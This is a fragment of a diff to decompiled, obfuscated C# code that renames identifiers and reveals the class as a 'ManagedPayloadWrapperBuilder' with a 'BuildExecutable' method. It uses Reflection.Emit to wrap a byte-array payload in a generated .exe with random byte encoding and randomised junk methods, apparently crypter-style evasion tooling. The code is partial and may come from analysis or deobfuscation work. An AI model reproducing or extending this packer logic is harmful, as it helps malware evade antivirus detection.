@@ -4,11 +4,11 @@ using System.Reflection;
 using System.Reflection.Emit;
 using System.Text;
 
-internal static class Class9
+internal static class ManagedPayloadWrapperBuilder
 {
-	internal static readonly Random random_0 = smethod_35();
+	internal static readonly Random Random = smethod_35();
 
-	internal static readonly Type[] type_0 = new Type[10]
+	internal static readonly Type[] CandidateParameterTypes = new Type[10]
 	{
 		smethod_9(typeof(void).TypeHandle),
 		smethod_9(typeof(int).TypeHandle),
@@ -24,7 +24,7 @@ internal static class Class9
 
 	private static void smethod_0(ILGenerator ilgenerator_0, byte[] byte_0)
 	{
-		byte b = (byte)smethod_4(random_0, 1, 256);
+		byte b = (byte)smethod_4(Random, 1, 256);
 		StringBuilder stringBuilder = smethod_5(byte_0.Length);
 		for (int i = 0; i < byte_0.Length; i++)
 		{
@@ -35,7 +35,7 @@ internal static class Class9
 		LocalBuilder localBuilder_2;
 		LocalBuilder localBuilder_;
 		LocalBuilder localBuilder_3;
-		switch (smethod_8(random_0, 3))
+		switch (smethod_8(Random, 3))
 		{
 		case 1:
 			localBuilder_4 = smethod_10(ilgenerator_0, smethod_9(typeof(object[]).TypeHandle));
@@ -158,13 +158,13 @@ internal static class Class9
 		}
 	}
 
-	public static void smethod_3(byte[] byte_0, string string_0, PEFileKinds pefileKinds_0 = PEFileKinds.WindowApplication)
+	public static void BuildExecutable(byte[] byte_0, string string_0, PEFileKinds pefileKinds_0 = PEFileKinds.WindowApplication)
 	{
 		AssemblyName assemblyName_ = smethod_21(Class171.smethod_418());
 		AssemblyBuilder assemblyBuilder_ = smethod_23(smethod_22(), assemblyName_, AssemblyBuilderAccess.Save);
 		ModuleBuilder moduleBuilder_ = smethod_26(assemblyBuilder_, smethod_24(assemblyName_), smethod_25(smethod_24(assemblyName_), ".exe"));
-		int num = smethod_4(random_0, 5, 30);
-		int num2 = smethod_8(random_0, num);
+		int num = smethod_4(Random, 5, 30);
+		int num2 = smethod_8(Random, num);
 		MethodBuilder methodBuilder = null;
 		for (int i = 0; i < num; i++)
 		{
